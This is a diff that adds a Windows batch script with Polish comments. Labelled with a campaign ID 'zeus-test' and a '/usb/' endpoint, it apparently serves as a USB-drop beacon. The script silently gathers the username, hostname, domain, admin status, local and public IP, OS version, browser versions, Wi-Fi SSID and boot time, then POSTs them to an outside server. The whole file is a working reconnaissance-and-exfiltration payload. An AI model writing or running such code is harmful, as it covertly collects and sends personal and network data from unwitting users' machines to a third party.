@@ -1,0 +1,72 @@
+@echo off
+setlocal ENABLEEXTENSIONS ENABLEDELAYEDEXPANSION
+
+REM === Konfiguracja nośnika i roli/kampanii ===
+set "RID=zeus-test"
+
+
+REM === Dane systemowe ===
+set "TIMESTAMP=%DATE%_%TIME%"
+set "USER=%USERNAME%"
+set "HOST=%COMPUTERNAME%"
+set "DOMAIN=%USERDOMAIN%"
+set "ADMIN=user"
+set "IP_LOCAL=brak"
+set "IP_PUBLIC=brak"
+set "OS=brak"
+set "BROWSER=brak"
+set "SSID=brak"
+set "SESDUR=brak"
+
+REM === Sprawdź uprawnienia administratora ===
+whoami /groups | find "S-1-5-32-544" >nul && set "ADMIN=admin"
+
+REM === Lokalny adres IP w sieci prywatnej ===
+for /f "tokens=2 delims=:" %%a in ('ipconfig ^| findstr /C:"IPv4"') do (
+    set "ipraw=%%a"
+    set "ipraw=!ipraw: =!"
+    echo !ipraw! | findstr /C:"192.168." >nul && set "IP_LOCAL=!ipraw!"
+)
+
+REM === 🌍 IP publiczny ===
+set "IP_PUBLIC=brak"
+for /f %%p in ('curl -s ifconfig.me') do set "IP_PUBLIC=%%p"
+
+REM === Wersja systemu operacyjnego ===
+for /f "tokens=*" %%a in ('ver') do (
+    set "OS=%%a"
+)
+
+REM === Detekcja przeglądarek ===
+reg query "HKLM\Software\Microsoft\Edge\BLBeacon" /v version >nul 2>&1 && (
+    for /f "tokens=3" %%v in ('reg query "HKLM\Software\Microsoft\Edge\BLBeacon" /v version') do set "BROWSER=Edge %%v"
+)
+reg query "HKLM\Software\Google\Chrome\BLBeacon" /v version >nul 2>&1 && (
+    for /f "tokens=3" %%v in ('reg query "HKLM\Software\Google\Chrome\BLBeacon" /v version') do set "BROWSER=Chrome %%v"
+)
+
+REM === Nazwa Wi-Fi ===
+for /f "tokens=2 delims=:" %%a in ('netsh wlan show interfaces ^| findstr /i "SSID" ^| findstr /v "BSSID"') do (
+    set "SSID=%%a"
+    set "SSID=!SSID: =!"
+)
+
+
+
+REM === Start systemu (systeminfo, z zamianą spacji i przecinków) ===
+for /f "tokens=2,* delims=:" %%a in ('systeminfo ^| findstr /C:"Czas uruchomienia systemu" /C:"System Boot Time"') do (
+    set "SESDUR=%%a:%%b"
+    set "SESDUR=!SESDUR:~1!"
+    set "SESDUR=!SESDUR: =_!"
+    set "SESDUR=!SESDUR:,=_!"
+)
+
+REM === Kompresja danych jako CSV-linia ===
+set "LINE=%RID%,%ROLE%,%TIMESTAMP%,%USER%,%HOST%,%IP_LOCAL%,%IP_PUBLIC%,%OS%,%DOMAIN%,%ADMIN%,%BROWSER%,%SSID%,%SESDUR%"
+
+REM === Wysłanie danych ===
+curl -s -X POST -H "Content-Type: application/x-www-form-urlencoded" ^
+     -d "data=%LINE%" ^
+     https://vvvvvv.com.pl/usb/log.php
+
+exit
